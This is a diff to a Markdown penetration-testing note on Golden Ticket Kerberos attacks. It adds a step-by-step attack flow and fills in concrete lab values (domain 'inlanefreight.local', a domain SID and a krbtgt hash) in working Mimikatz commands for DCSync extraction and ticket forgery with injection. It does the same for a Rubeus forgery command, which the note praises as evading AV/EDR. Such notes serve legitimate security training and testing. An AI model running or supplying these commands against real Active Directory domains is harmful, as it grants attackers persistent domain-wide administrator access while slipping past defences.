@@ -1,3 +1,16 @@
+# 🪙 Golden Ticket (TGT Forgery)
+
+> [!TLDR]
+> **WHEN:** You have the domain's `krbtgt` NTLM hash or AES key (from DCSync or NTDS) and want persistent, domain-wide admin that survives password resets of the account you compromised.
+>
+> **FLOW:** GET krbtgt HASH → GET DOMAIN SID → FORGE TGT (RID 500 / groups 512,519) → INJECT (`/ptt`) → ACCESS ANY SERVICE
+>
+> **PRIMARY CHECKS:** `lsadump::dcsync /user:krbtgt` · domain SID · `kerberos::golden` / `Rubeus golden`
+>
+> **GOAL:** Forge a Ticket Granting Ticket as any user with Domain/Enterprise Admin group membership, granting access to every service in the domain without the KDC ever validating the account.
+
+---
+
 > [!CHECK] **Golden Ticket (TGT Forgery)**
 > - [ ] Forge a Kerberos Ticket Granting Ticket (TGT) to gain persistent, domain-wide administrative access, even if the original compromised account is disabled.
 > 
@@ -8,14 +21,14 @@
 > > [!EXAMPLE] Mimikatz Execution
 > > ```powershell
 > > # 1. Extract the krbtgt hash via DCSync (requires DA or equivalent privileges)
-> > lsadump::dcsync /user:corp\krbtgt /domain:corp.local
+> > lsadump::dcsync /user:inlanefreight\krbtgt /domain:inlanefreight.local
 > > 
 > > # 2. Forge a TGT for a fake user with Domain Admin (512) and Enterprise Admin (519) RIDs, and inject it into memory (/ptt)
-> > kerberos::golden /user:FakeAdmin /domain:corp.local /sid:S-1-5-21-<DOMAIN_SID> /krbtgt:<krbtgt_NTLM_Hash> /id:500 /groups:512,519 /ptt
+> > kerberos::golden /user:FakeAdmin /domain:inlanefreight.local /sid:S-1-5-21-3842939050-3880317879-2865463114 /krbtgt:9d765b482771505cbe97411065964d5f /id:500 /groups:512,519 /ptt
 > > ```
 > 
 > > [!SUCCESS] Rubeus Alternative (Modern & Evasive)
 > > ```powershell
 > > # Forge and inject a Golden Ticket using Rubeus (often bypasses basic AV/EDR better than Mimikatz)
-> > Rubeus.exe golden /user:FakeAdmin /domain:corp.local /sid:S-1-5-21-<DOMAIN_SID> /rc4:<krbtgt_NTLM_Hash> /userid:500 /groups:512,519 /ptt
+> > Rubeus.exe golden /user:FakeAdmin /domain:inlanefreight.local /sid:S-1-5-21-3842939050-3880317879-2865463114 /rc4:9d765b482771505cbe97411065964d5f /userid:500 /groups:512,519 /ptt
 > > ```
